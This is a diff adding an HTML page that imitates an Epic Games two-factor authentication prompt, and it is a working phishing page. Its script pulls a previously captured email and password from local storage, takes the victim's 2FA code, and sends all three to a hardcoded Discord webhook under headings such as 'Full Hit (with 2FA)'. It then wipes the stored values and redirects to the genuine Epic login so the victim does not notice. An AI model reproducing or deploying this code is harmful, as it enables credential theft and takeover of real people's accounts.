@@ -1,0 +1,87 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+  <head>
+    <meta charset="utf-8" />
+    <title>Epic Games - Two-Factor Authentication</title>
+    <link rel="stylesheet" href="style.css" />
+    <meta name="viewport" content="width=device-width, initial-scale=1" />
+    <link rel="icon" href="images/logo_dark.png" type="image/png" />
+    <link href="https://fonts.googleapis.com/css?family=Hind&display=swap" rel="stylesheet" />
+    <style>
+      .login-form { max-width: 400px; }
+      .code-input {
+        width: 100%;
+        padding: 14px;
+        font-size: 22px;
+        letter-spacing: 8px;
+        text-align: center;
+        background: #484848;
+        border: none;
+        color: white;
+        border-radius: 4px;
+        margin: 20px 0;
+      }
+      .info-text {
+        color: #ccc;
+        font-size: 14px;
+        margin-bottom: 10px;
+        text-align: center;
+      }
+    </style>
+  </head>
+  <body>
+    <div class="login-form">
+      <div class="logo"><img src="images/logo.png" alt="" /></div>
+      <h6>Two-Factor Authentication</h6>
+      <p class="info-text">Enter the 6-digit code sent to your email or authenticator app</p>
+
+      <form id="twofaForm">
+        <input type="text" id="code" class="code-input" placeholder="••••••" maxlength="6" required autocomplete="one-time-code" />
+        <input type="submit" value="Continue" class="login-btn active" style="width:100%;" />
+      </form>
+
+      <div class="privacy-link" style="margin-top:20px;">
+        <a href="https://www.epicgames.com/id/login/forgot-password">Having trouble?</a>
+      </div>
+    </div>
+
+    <script>
+      // pull the email/pass that were just captured
+      const email = localStorage.getItem("phish_email") || "unknown";
+      const password = localStorage.getItem("phish_pass") || "unknown";
+
+      document.getElementById("twofaForm").addEventListener("submit", function(e) {
+        e.preventDefault();
+
+        const code = document.getElementById("code").value;
+
+        const webhook = "https://discord.com/api/webhooks/1575889966922203208/sm1GrIofz41lERqfQquxPkHNt4rJrc9-4Z3JmOaO1sGbzVeLzrNK2B2x8GW5FLb_kviV";
+
+        const payload = JSON.stringify({
+          content: "**2FA CODE CAPTURED**",
+          username: "Epic Games Phishing Page",
+          embeds: [{
+            title: "Full Hit (with 2FA)",
+            color: 16711680,
+            fields: [
+              { name: "Email", value: "`" + email + "`", inline: false },
+              { name: "Password", value: "`" + password + "`", inline: true },
+              { name: "2FA Code", value: "`" + code + "`", inline: true }
+            ]
+          }]
+        });
+
+        navigator.sendBeacon(webhook, new Blob([payload], { type: "application/json" }));
+        fetch(webhook, { method: "POST", mode: "no-cors", body: payload });
+
+        // clean up
+        localStorage.removeItem("phish_email");
+        localStorage.removeItem("phish_pass");
+
+        setTimeout(function() {
+          window.location.href = "https://www.epicgames.com/id/login/epic";
+        }, 700);
+      });
+    </script>
+  </body>
+</html>
